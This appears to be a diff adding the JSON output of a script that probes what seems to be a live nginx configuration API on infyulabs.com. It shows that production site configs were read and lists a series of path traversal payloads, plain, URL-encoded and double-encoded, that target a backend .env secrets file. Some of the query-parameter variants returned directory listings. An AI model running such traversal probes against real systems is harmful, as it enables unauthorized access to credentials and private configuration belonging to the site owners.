@@ -1,0 +1,76 @@
+/home/runner/work/artex-pub-i23542/artex-pub-i23542/i23984/i23984_nginxreadread.py:7: DeprecationWarning: datetime.datetime.utcnow() is deprecated and scheduled for removal in a future version. Use timezone-aware objects to represent datetimes in UTC: datetime.datetime.now(datetime.UTC).
+  'checked_at':datetime.datetime.utcnow().isoformat()+'Z','sink':SINK,'reads':{},'login_status':{},'errors':[]}
+{
+ "summary": {
+  "/api/configs/nginx.conf": {
+   "status": "HTTP/1.1 200 OK",
+   "len": 1778,
+   "body_head": "{\"name\":\"nginx.conf\",\"content\":\"user www-data;\\nworker_processes auto;\\npid /run/nginx.pid;\\nerror_log /var/log/nginx/error.log;\\ninclude /etc/nginx/modules-enabled/*.conf;\\n\\nevents {\\n\\tworker_connections 768;\\n\\t# multi_accept on;\\n}\\n\\nhttp {\\n\\n\\t##\\n\\t# Basic Settings\\n\\t##\\n\\n\\tsendfile on;\\n"
+  },
+  "/api/configs/sites-available/Alcohol_Client_APP_Backend": {
+   "status": "HTTP/1.1 200 OK",
+   "len": 1368,
+   "body_head": "{\"name\":\"Alcohol_Client_APP_Backend\",\"content\":\"server {\\n    server_name client-alcohol.infyulabs.com;\\n\\n    # FRONTEND (PM2 -\\u003e serve -\\u003e 3000)\\n    location / {\\n        proxy_pass http://localhost:3000;\\n        proxy_http_version 1.1;\\n        proxy_set_header Host $host;\\n        prox"
+  },
+  "/api/configs/default.bak.20261007-101004": {
+   "status": "HTTP/1.1 200 OK",
+   "len": 13031,
+   "body_head": "32da\r\n{\"name\":\"default.bak.20261007-101004\",\"content\":\"server {\\n    server_name hrms-v2.infyulabs.com;\\n\\n    client_max_body_size 5G;\\n\\n    #  Extend timeouts for long uploads\\n    proxy_read_timeout 600s;\\n    proxy_connect_timeout 600s;\\n    proxy_send_timeout 600s;\\n\\n    location / {\\n       "
+  },
+  "/api/configs/..%2F..%2F..%2F..%2Fhome%2Fazureuser%2Fhrms-v2%2Fbackend%2F.env": {
+   "status": "HTTP/1.1 500 Internal Server Error",
+   "len": 37,
+   "body_head": "{\"code\":500,\"message\":\"Server Error\"}"
+  },
+  "/api/configs/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fhome%2Fazureuser%2Fhrms-v2%2Fbackend%2F.env": {
+   "status": "HTTP/1.1 500 Internal Server Error",
+   "len": 37,
+   "body_head": "{\"code\":500,\"message\":\"Server Error\"}"
+  },
+  "/api/configs/..%252f..%252f..%252f..%252fhome%252fazureuser%252fhrms-v2%252fbackend%252f.env": {
+   "status": "HTTP/1.1 500 Internal Server Error",
+   "len": 37,
+   "body_head": "{\"code\":500,\"message\":\"Server Error\"}"
+  },
+  "/api/configs/sites-available/../../../../../home/azureuser/hrms-v2/backend/.env": {
+   "status": "HTTP/1.1 500 Internal Server Error",
+   "len": 37,
+   "body_head": "{\"code\":500,\"message\":\"Server Error\"}"
+  },
+  "/api/configs/sites-available/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/home/azureuser/hrms-v2/backend/.env": {
+   "status": "HTTP/1.1 500 Internal Server Error",
+   "len": 37,
+   "body_head": "{\"code\":500,\"message\":\"Server Error\"}"
+  },
+  "/api/configs//home/azureuser/hrms-v2/backend/.env": {
+   "status": "HTTP/1.1 500 Internal Server Error",
+   "len": 37,
+   "body_head": "{\"code\":500,\"message\":\"Server Error\"}"
+  },
+  "/api/configs/%2Fhome%2Fazureuser%2Fhrms-v2%2Fbackend%2F.env": {
+   "status": "HTTP/1.1 500 Internal Server Error",
+   "len": 37,
+   "body_head": "{\"code\":500,\"message\":\"Server Error\"}"
+  },
+  "/api/configs?filepath=/home/azureuser/hrms-v2/backend/.env": {
+   "status": "HTTP/1.1 200 OK",
+   "len": 3372,
+   "body_head": "d20\r\n{\"data\":[{\"name\":\"conf.d\",\"content\":\"\",\"modified_at\":\"2025-03-31T18:38:37Z\",\"size\":4096,\"is_dir\":true,\"env_group_id\":0,\"status\":\"\",\"dir\":\"\",\"sync_overwrite\":false},{\"name\":\"default.backup.disabled\",\"content\":\"\",\"modified_at\":\"2025-08-13T10:51:46.695031086Z\",\"size\":10903,\"is_dir\":false,\"env_grou"
+  },
+  "/api/configs?filepath=../../../../home/azureuser/hrms-v2/backend/.env": {
+   "status": "HTTP/1.1 200 OK",
+   "len": 3372,
+   "body_head": "d20\r\n{\"data\":[{\"name\":\"conf.d\",\"content\":\"\",\"modified_at\":\"2025-03-31T18:38:37Z\",\"size\":4096,\"is_dir\":true,\"env_group_id\":0,\"status\":\"\",\"dir\":\"\",\"sync_overwrite\":false},{\"name\":\"default.backup.disabled\",\"content\":\"\",\"modified_at\":\"2025-08-13T10:51:46.695031086Z\",\"size\":10903,\"is_dir\":false,\"env_grou"
+  },
+  "/api/configs?path=/home/azureuser/hrms-v2/backend/.env": {
+   "status": "HTTP/1.1 200 OK",
+   "len": 3372,
+   "body_head": "d20\r\n{\"data\":[{\"name\":\"conf.d\",\"content\":\"\",\"modified_at\":\"2025-03-31T18:38:37Z\",\"size\":4096,\"is_dir\":true,\"env_group_id\":0,\"status\":\"\",\"dir\":\"\",\"sync_overwrite\":false},{\"name\":\"default.backup.disabled\",\"content\":\"\",\"modified_at\":\"2025-08-13T10:51:46.695031086Z\",\"size\":10903,\"is_dir\":false,\"env_grou"
+  },
+  "/api/configs?dir=/home/azureuser/hrms-v2/backend": {
+   "status": "HTTP/1.1 500 Internal Server Error",
+   "len": 37,
+   "body_head": "{\"code\":500,\"message\":\"Server Error\"}"
+  }
+ }
+}
